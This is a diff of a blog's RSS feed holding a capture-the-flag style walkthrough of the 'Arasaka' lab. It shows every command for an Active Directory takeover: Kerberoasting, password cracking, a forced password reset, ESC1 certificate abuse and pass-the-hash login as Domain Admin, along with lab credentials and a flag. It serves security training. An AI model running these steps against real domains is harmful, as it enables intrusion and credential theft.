@@ -1,223 +1,809 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>Smb on Null Blog</title>
     <link>https://nvru.github.io/tags/smb/</link>
     <description>Recent content in Smb on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Thu, 03 Dec 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/smb/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Thu, 03 Dec 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/smb/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>Arasaka - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hsm/arasaka/</link>
       <pubDate>Thu, 03 Dec 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hsm/arasaka/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform:&lt;/strong&gt; HackSmarter&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS:&lt;/strong&gt; Windows Server&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty:&lt;/strong&gt; &lt;code&gt;Easy&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.200.129.62&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine:&lt;/strong&gt; &lt;code&gt;10.1.165.162&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Hostname:&lt;/strong&gt; &lt;code&gt;DC01.hacksmarter.local&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Domain:&lt;/strong&gt; &lt;code&gt;hacksmarter.local&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Initial Credentials:&lt;/strong&gt; &lt;code&gt;faraday:hacksmarter123&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to perform an internal penetration test against the client&amp;rsquo;s Active Directory Domain Controller, identify security weaknesses, and assess whether privileges could be escalated from a standard domain user to Domain Administrator.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.1.165.162 -b &lt;span style=&#34;color:#ae81ff&#34;&gt;500&lt;/span&gt; -- -Pn -sC -sV -A -oN nmap/init
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT      STATE SERVICE          VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;53/tcp    open  domain           DNS
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;88/tcp    open  kerberos-sec     Microsoft Windows Kerberos
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;135/tcp   open  msrpc            Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;139/tcp   open  netbios-ssn      Microsoft Windows NetBIOS
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;389/tcp   open  ldap             Microsoft Active Directory LDAP
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;445/tcp   open  microsoft-ds     SMB
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;464/tcp   open  kpasswd5         Kerberos Password Service
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;593/tcp   open  ncacn_http       Microsoft Windows RPC over HTTP
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;636/tcp   open  ssl/ldap         Microsoft Active Directory LDAPS
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3268/tcp  open  ldap             Active Directory Global Catalog
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3269/tcp  open  ssl/ldap         Active Directory Global Catalog SSL
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3389/tcp  open  ms-wbt-server    Remote Desktop Protocol
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;5985/tcp  open  http             Microsoft HTTPAPI 2.0
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;9389/tcp  open  mc-nmf           .NET Message Framing
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49664/tcp open  msrpc            Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49669/tcp open  msrpc            Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;52759/tcp open  ncacn_http       Microsoft Windows RPC over HTTP
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;52760/tcp open  msrpc            Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;52772/tcp open  msrpc            Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;52788/tcp open  msrpc            Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;52802/tcp open  msrpc            Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;52820/tcp open  msrpc            Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Additional findings:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Arasaka lab (Easy Windows / Active Directory).</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackSmarter</li>
+<li><strong>OS:</strong> Windows Server</li>
+<li><strong>Difficulty:</strong> <code>Easy</code></li>
+<li><strong>Attacker IP:</strong> <code>10.200.129.62</code></li>
+<li><strong>Target Machine:</strong> <code>10.1.165.162</code></li>
+<li><strong>Hostname:</strong> <code>DC01.hacksmarter.local</code></li>
+<li><strong>Domain:</strong> <code>hacksmarter.local</code></li>
+<li><strong>Initial Credentials:</strong> <code>faraday:hacksmarter123</code></li>
+</ul>
+<p>The objective was to perform an internal penetration test against the client&rsquo;s Active Directory Domain Controller, identify security weaknesses, and assess whether privileges could be escalated from a standard domain user to Domain Administrator.</p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.1.165.162 -b <span style="color:#ae81ff">500</span> -- -Pn -sC -sV -A -oN nmap/init
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT      STATE SERVICE          VERSION
+</span></span><span style="display:flex;"><span>53/tcp    open  domain           DNS
+</span></span><span style="display:flex;"><span>88/tcp    open  kerberos-sec     Microsoft Windows Kerberos
+</span></span><span style="display:flex;"><span>135/tcp   open  msrpc            Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>139/tcp   open  netbios-ssn      Microsoft Windows NetBIOS
+</span></span><span style="display:flex;"><span>389/tcp   open  ldap             Microsoft Active Directory LDAP
+</span></span><span style="display:flex;"><span>445/tcp   open  microsoft-ds     SMB
+</span></span><span style="display:flex;"><span>464/tcp   open  kpasswd5         Kerberos Password Service
+</span></span><span style="display:flex;"><span>593/tcp   open  ncacn_http       Microsoft Windows RPC over HTTP
+</span></span><span style="display:flex;"><span>636/tcp   open  ssl/ldap         Microsoft Active Directory LDAPS
+</span></span><span style="display:flex;"><span>3268/tcp  open  ldap             Active Directory Global Catalog
+</span></span><span style="display:flex;"><span>3269/tcp  open  ssl/ldap         Active Directory Global Catalog SSL
+</span></span><span style="display:flex;"><span>3389/tcp  open  ms-wbt-server    Remote Desktop Protocol
+</span></span><span style="display:flex;"><span>5985/tcp  open  http             Microsoft HTTPAPI 2.0
+</span></span><span style="display:flex;"><span>9389/tcp  open  mc-nmf           .NET Message Framing
+</span></span><span style="display:flex;"><span>49664/tcp open  msrpc            Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>49669/tcp open  msrpc            Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>52759/tcp open  ncacn_http       Microsoft Windows RPC over HTTP
+</span></span><span style="display:flex;"><span>52760/tcp open  msrpc            Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>52772/tcp open  msrpc            Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>52788/tcp open  msrpc            Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>52802/tcp open  msrpc            Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>52820/tcp open  msrpc            Microsoft Windows RPC
+</span></span></code></pre></div><p>Additional findings:</p>
+<ul>
+<li><strong>Hostname:</strong> <code>DC01</code></li>
+<li><strong>Domain:</strong> <code>hacksmarter.local</code></li>
+<li><strong>FQDN:</strong> <code>DC01.hacksmarter.local</code></li>
+<li><strong>OS:</strong> Windows Server</li>
+<li><strong>Certificate Authority:</strong> <code>hacksmarter-DC01-CA</code></li>
+<li><strong>SMB signing:</strong> Enabled and required</li>
+<li><strong>Clock skew:</strong> Approximately <code>-2</code> seconds</li>
+<li><strong>RDP:</strong> Port <code>3389</code> open</li>
+<li><strong>WinRM:</strong> Port <code>5985</code> open</li>
+<li><strong>LDAP / LDAPS:</strong> Ports <code>389</code> and <code>636</code> open</li>
+</ul>
+<p>The scan identified a Windows Active Directory Domain Controller exposing standard AD services. The presence of a Certificate Authority suggested that Active Directory Certificate Services may also be deployed.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="smb--ldap">SMB &amp; LDAP</h3>
+<p>I first checked for null and guest access, but neither was enabled.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.165.162 -u <span style="color:#e6db74">&#39;&#39;</span> -p <span style="color:#e6db74">&#39;&#39;</span>
+</span></span><span style="display:flex;"><span>nxc smb 10.1.165.162 -u <span style="color:#e6db74">&#39;&#39;</span> -p <span style="color:#e6db74">&#39;&#39;</span> --shares
+</span></span><span style="display:flex;"><span>nxc smb 10.1.165.162 -u <span style="color:#e6db74">&#39;guest&#39;</span> -p <span style="color:#e6db74">&#39;&#39;</span>
+</span></span></code></pre></div><p><img alt="Guest SMB check" loading="lazy" src="/images/hsm/arasaka/01.png"></p>
+<p>I then tested the provided credentials. They worked, confirming valid domain access as <code>faraday</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.165.162 -u <span style="color:#e6db74">&#39;faraday&#39;</span> -p <span style="color:#e6db74">&#39;hacksmarter123&#39;</span>
+</span></span><span style="display:flex;"><span>nxc smb 10.1.165.162 -u <span style="color:#e6db74">&#39;faraday&#39;</span> -p <span style="color:#e6db74">&#39;hacksmarter123&#39;</span> --shares
+</span></span></code></pre></div><p><img alt="Faraday SMB access" loading="lazy" src="/images/hsm/arasaka/02.png"></p>
+<p>LDAP authentication also worked.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc ldap hacksmarter.local -u <span style="color:#e6db74">&#39;faraday&#39;</span> -p <span style="color:#e6db74">&#39;hacksmarter123&#39;</span>
+</span></span></code></pre></div><p><img alt="LDAP authentication" loading="lazy" src="/images/hsm/arasaka/03.png"></p>
+<hr>
+<h3 id="bloodhound">BloodHound</h3>
+<p>With valid credentials, I collected BloodHound data.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>bloodhound-ce-python -u <span style="color:#e6db74">&#39;faraday&#39;</span> -p <span style="color:#e6db74">&#39;hacksmarter123&#39;</span> -d hacksmarter.local <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -dc DC01.hacksmarter.local -ns 10.1.165.162 -c all --zip
+</span></span></code></pre></div><p><img alt="BloodHound collection" loading="lazy" src="/images/hsm/arasaka/04.png"></p>
+<p>Faraday did not have interesting outbound permissions.</p>
+<p><img alt="Faraday permissions" loading="lazy" src="/images/hsm/arasaka/05.png"></p>
+<p>Looking at Domain Admins, I found that <code>THE_EMPEROR</code> was a member of the group.</p>
+<p><img alt="Domain Admins" loading="lazy" src="/images/hsm/arasaka/06.png"></p>
+<p>I also identified Kerberoastable users, including <code>alt.svc</code> and <code>yorinobu</code>.</p>
+<p><img alt="Kerberoastable users" loading="lazy" src="/images/hsm/arasaka/07.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="faraday--altsvc">faraday → alt.svc</h3>
+<p>I performed Kerberoasting against the domain and obtained a hash for <code>alt.svc</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc ldap hacksmarter.local -u faraday -p hacksmarter123 --kerberoasting output.txt
+</span></span></code></pre></div><p><img alt="Kerberoasting" loading="lazy" src="/images/hsm/arasaka/08.png"></p>
+<p>I cracked the hash with Hashcat and rockyou.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>hashcat -m <span style="color:#ae81ff">13100</span> -a <span style="color:#ae81ff">0</span> output.txt /usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt
+</span></span></code></pre></div><p>The recovered password was:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>babygirl1
+</span></span></code></pre></div><p><img alt="Cracked hash" loading="lazy" src="/images/hsm/arasaka/09.png"></p>
+<p>I validated the credentials over SMB.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.165.162 -u <span style="color:#e6db74">&#39;alt.svc&#39;</span> -p <span style="color:#e6db74">&#39;babygirl1&#39;</span> --shares
+</span></span></code></pre></div><p><img alt="alt.svc SMB access" loading="lazy" src="/images/hsm/arasaka/10.png"></p>
+<hr>
+<h3 id="altsvc--yorinobu">alt.svc → yorinobu</h3>
+<p>BloodHound showed a path from <code>alt.svc</code> to <code>yorinobu</code>. I used bloodyAD to reset <code>yorinobu</code>&rsquo;s password.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>bloodyAD --host DC01.hacksmarter.local -d hacksmarter.local <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -u <span style="color:#e6db74">&#39;alt.svc&#39;</span> -p <span style="color:#e6db74">&#39;babygirl1&#39;</span> set password <span style="color:#e6db74">&#39;yorinobu&#39;</span> <span style="color:#e6db74">&#39;Password123!&#39;</span>
+</span></span></code></pre></div><p><img alt="Password reset" loading="lazy" src="/images/hsm/arasaka/11.png"></p>
+<p>I confirmed the new password worked.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.165.162 -u <span style="color:#e6db74">&#39;yorinobu&#39;</span> -p <span style="color:#e6db74">&#39;Password123!&#39;</span> --shares
+</span></span></code></pre></div><p><img alt="yorinobu SMB access" loading="lazy" src="/images/hsm/arasaka/12.png"></p>
+<p>BloodHound also showed that <code>yorinobu</code> was a member of Remote Desktop Users.</p>
+<p><img alt="Remote Desktop Users" loading="lazy" src="/images/hsm/arasaka/13.png"></p>
+<hr>
+<h3 id="yorinobu--soulkillersvc">yorinobu → soulkiller.svc</h3>
+<p>BloodHound revealed that <code>yorinobu</code> had <code>GenericWrite</code> over <code>SOULKILLER.SVC</code>.</p>
+<p><img alt="GenericWrite over soulkiller.svc" loading="lazy" src="/images/hsm/arasaka/14.png"></p>
+<p>This permission can be abused for targeted Kerberoasting by setting an SPN on the target account and requesting a service ticket. I used <code>targetedKerberoast</code> to automate the attack.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>git clone https://github.com/ShutdownRepo/targetedKerberoast.git
+</span></span><span style="display:flex;"><span>cd targetedKerberoast/
+</span></span><span style="display:flex;"><span>python -m venv .venv
+</span></span><span style="display:flex;"><span>source .venv/bin/activate
+</span></span><span style="display:flex;"><span>pip install -r requirements.txt
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>python targetedKerberoast.py -v -d <span style="color:#e6db74">&#34;hacksmarter.local&#34;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -u <span style="color:#e6db74">&#34;yorinobu&#34;</span> -p <span style="color:#e6db74">&#34;Password123!&#34;</span> -o Kerberoastables.txt
+</span></span></code></pre></div><p><img alt="Targeted Kerberoast" loading="lazy" src="/images/hsm/arasaka/15.png"></p>
+<p>The output contained hashes for both <code>alt.svc</code> and <code>soulkiller.svc</code>.</p>
+<p><img alt="Kerberoastable hashes" loading="lazy" src="/images/hsm/arasaka/16.png"></p>
+<p>I cracked the <code>soulkiller.svc</code> hash with Hashcat.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>hashcat -m <span style="color:#ae81ff">13100</span> -a <span style="color:#ae81ff">0</span> Kerberoastables.txt /usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt
+</span></span></code></pre></div><p>The recovered password was:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>MYPassword123#
+</span></span></code></pre></div><p><img alt="Cracked soulkiller hash" loading="lazy" src="/images/hsm/arasaka/17.png"></p>
+<p>I validated the credentials.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc ldap hacksmarter.local -u <span style="color:#e6db74">&#39;soulkiller.svc&#39;</span> -p <span style="color:#e6db74">&#39;MYPassword123#&#39;</span>
+</span></span></code></pre></div><p><img alt="soulkiller.svc LDAP access" loading="lazy" src="/images/hsm/arasaka/18.png"></p>
+<hr>
+<h3 id="soulkillersvc--the_emperor-esc1">soulkiller.svc → THE_EMPEROR (ESC1)</h3>
+<p>After checking SMB and BloodHound with <code>soulkiller.svc</code>, I looked for vulnerable AD CS templates.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>certipy find -u <span style="color:#e6db74">&#39;soulkiller.svc&#39;</span> -p <span style="color:#e6db74">&#39;MYPassword123#&#39;</span> -dc-ip 10.1.165.162 <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -target DC01.hacksmarter.local -vulnerable
+</span></span></code></pre></div><p>Certipy identified the <code>AI_Takeover</code> template as vulnerable to <strong>ESC1</strong>.</p>
+<p><img alt="ESC1 vulnerable template" loading="lazy" src="/images/hsm/arasaka/19.png"></p>
+<p>ESC1 allows a low-privileged user to request a certificate that specifies an arbitrary identity and then authenticate as that account. I requested a certificate impersonating <code>THE_EMPEROR@hacksmarter.local</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>certipy req -username soulkiller.svc -password <span style="color:#e6db74">&#39;MYPassword123#&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -ca hacksmarter-DC01-CA -target DC01.hacksmarter.local <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -template AI_Takeover -upn THE_EMPEROR@hacksmarter.local -dc-ip 10.1.165.162
+</span></span></code></pre></div><p>An initial attempt failed due to DNS resolution, but specifying the DC IP resolved the issue.</p>
+<p><img alt="Failed certificate request" loading="lazy" src="/images/hsm/arasaka/20.png"></p>
+<p>Certipy successfully issued the certificate and saved it as <code>the_emperor_10.pfx</code>.</p>
+<p><img alt="Certificate issued" loading="lazy" src="/images/hsm/arasaka/21.png"></p>
+<p>I authenticated with the PFX to retrieve <code>THE_EMPEROR</code>&rsquo;s NT hash.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>certipy auth -pfx the_emperor_10.pfx -dc-ip 10.1.165.162
+</span></span></code></pre></div><p><img alt="Certipy auth" loading="lazy" src="/images/hsm/arasaka/22.png"></p>
+<p>The recovered hash was:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>aad3b435b51404eeaad3b435b51404eee:d87640dbd083dc7f90f5f30bd6789b133
+</span></span></code></pre></div><p>Finally, I authenticated over WinRM as <code>THE_EMPEROR</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>evil-winrm-py -i hacksmarter.local -u the_emperor -H d87640dbd083dc7f90f5f30bd6789b133
+</span></span></code></pre></div><p><img alt="THE_EMPEROR WinRM shell" loading="lazy" src="/images/hsm/arasaka/23.png"></p>
+<p>This confirmed Domain Administrator access.</p>
+<hr>
+<h2 id="tools">Tools</h2>
+<h3 id="enumeration-1">Enumeration</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>pipx install git+https://github.com/Pennyw0rth/NetExec
+</span></span><span style="display:flex;"><span>pipx install bloodhound-ce
+</span></span></code></pre></div><h3 id="privilege-escalation--access">Privilege Escalation / Access</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>pipx install bloodyAD
+</span></span><span style="display:flex;"><span>pipx install certipy-ad
+</span></span><span style="display:flex;"><span>pipx install evil-winrm-py
+</span></span></code></pre></div><h3 id="targeted-kerberoasting">Targeted Kerberoasting</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>git clone https://github.com/ShutdownRepo/targetedKerberoast.git
+</span></span><span style="display:flex;"><span>cd targetedKerberoast/
+</span></span><span style="display:flex;"><span>python -m venv .venv
+</span></span><span style="display:flex;"><span>source .venv/bin/activate
+</span></span><span style="display:flex;"><span>pip install -r requirements.txt
+</span></span></code></pre></div><hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>faraday:hacksmarter123
+</span></span><span style="display:flex;"><span>alt.svc:babygirl1
+</span></span><span style="display:flex;"><span>yorinobu:Password123!
+</span></span><span style="display:flex;"><span>soulkiller.svc:MYPassword123#
+</span></span><span style="display:flex;"><span>THE_EMPEROR:aad3b435b51404eeaad3b435b51404eee:d87640dbd083dc7f90f5f30bd6789b133
+</span></span></code></pre></div><h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>root:fcf1dd0f08d1068a2f151fd2ec5ecf05
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Kitsune - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hsm/kitsune/</link>
       <pubDate>Thu, 26 Nov 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hsm/kitsune/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform:&lt;/strong&gt; HackSmarter&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS:&lt;/strong&gt; Windows&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty:&lt;/strong&gt; &lt;code&gt;Easy&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.1.68.87&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine:&lt;/strong&gt; &lt;code&gt;10.200.124.206&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to perform an internal penetration test against the client&amp;rsquo;s Domain Controller, identify vulnerabilities, and assess the potential for full Active Directory domain compromise.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
